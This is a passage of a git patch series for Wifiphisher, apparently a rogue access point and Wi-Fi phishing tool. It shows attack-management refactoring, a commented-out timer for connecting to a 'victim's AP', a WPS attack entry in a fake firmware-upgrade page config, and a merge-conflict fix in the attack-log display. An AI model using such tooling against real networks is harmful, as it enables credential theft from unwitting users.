++                    raise AttackError(self.error)
+             except IOError as e:
+                 if e.errno == 99:  #if we didn't get the ip return False
+                     return False
+@@ -241,7 +226,7 @@ def check_ip(self):
+                     continue
+                 else :
+                     return False
+-        return ip #return the ip we got
++        return True
+ 
+ 
+ 
+@@ -285,16 +270,16 @@ def __init__(self, needs, recv_needs):
+                     str(needs))
+ 
+         Exception.__init__(self, message)
+-class AttackAlreadyRunning(Exception):
++
++class AttackError(Exception):
+ 
+     """
+-    Exception class to raise if an attack is already running
++    Exception class to raise if an attack has an error
+     """
+ 
+-    def __init__(self):
++    def __init__(self, error):
+ 
+-        message = ("An attack is currently running, you can't have"
+-                    "more than one attack running at the same time!\n")
++        message = ("Attack error incurred : "+error)
+ 
+         Exception.__init__(self, message)
+ 
+@@ -313,3 +298,25 @@ def __init__(self, attack, attacks):
+                     "a valid attack")
+ 
+         Exception.__init__(self, message)
++
++
++
++    #def timer(self):
++
++    #    """
++    #    This timer counts how many seconds passed
++    #    from the start point, it checks if it's been more
++    #    than two mins and if we are connected to the
++    #    victim's AP.
++    #    If it's been 2 mins or more stop everything.
++    #    """
++
++    #    secs = 0
++    #    while secs < 120 : #while it's been less than 2mins
++    #        ip = self.check_ip() #check if we got an ip from the AP
++    #        if not ip:
++    #            time.sleep(1)
++    #            secs += 1.2
++    #        else :
++    #            self.done() #if we did we're done
++    #    self.stop() #it's been more than 2mins
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index a2349e8a..d803fcd2 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -745,7 +745,7 @@ def start(self):
+             attack_name = template.get_attack_name()
+             manage_attack = attacks.Manage(attack_name)
+             might = {"deauth-object":deauthentication, "deauth_iface":mon_iface_name,
+-                    "target_bssid":ap_mac, "ap_iface":ap_iface}
++                    "target_bssid":ap_mac, "ap_iface":ap_iface, "network_manager":self.network_manager}
+             needs = manage_attack.provide()
+             provide = []
+             for key, value in might.iteritems() :
+
+From 9b24ed7c30edda0e0188e766ed3fe98db1a8b5de Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Mon, 27 Mar 2017 16:45:34 +0200
+Subject: [PATCH 7/7] Fixed conflict
+
+---
+ .../data/phishing-pages/firmware-upgrade/config.ini    |  5 +++--
+ wifiphisher/pywifiphisher.py                           | 10 +++-------
+ 2 files changed, 6 insertions(+), 9 deletions(-)
+
+diff --git a/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini b/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
+index 32b3b87c..e8d43111 100644
+--- a/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
++++ b/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
+@@ -8,5 +8,6 @@ firmware_version: 1.0.12
+ # Comment in the line below to override automatic vendor detection
+ # target_ap_vendor: AP_VENDOR
+ 
+-[attack]
+-attack-name : wps_pbc
++#Attack section
++#[attack]
++#attack-name : wps_pbc
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 802a8c31..bffb75a0 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -781,15 +781,11 @@ def start(self):
+                         print term.move(13,0) + term.blue("HTTP requests: ")
+                         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
+                             proc = check_output(['tail', '-5', '/tmp/wifiphisher-webserver.tmp'])
+-<<<<<<< HEAD
+-                            print term.move(18,0) + proc
+-                        print term.move(25,0) + term.blue("Attack logs: ")
++                            print term.move(14,0) + proc
++                        print term.move(20,0) + term.blue("Attack logs: ")
+                         if os.path.isfile('/tmp/wifiphisher-attacks.tmp'): #Reading attack logs
+                             proc = check_output(['tail', '-5', '/tmp/wifiphisher-attacks.tmp'])
+-                            print term.move(26,0) + proc
+-=======
+-                            print term.move(14,0) + proc
+->>>>>>> upstream/master
++                            print term.move(21,0) + proc
+                         if phishinghttp.terminate and args.quitonsuccess:
+                             raise KeyboardInterrupt
+         except KeyboardInterrupt:
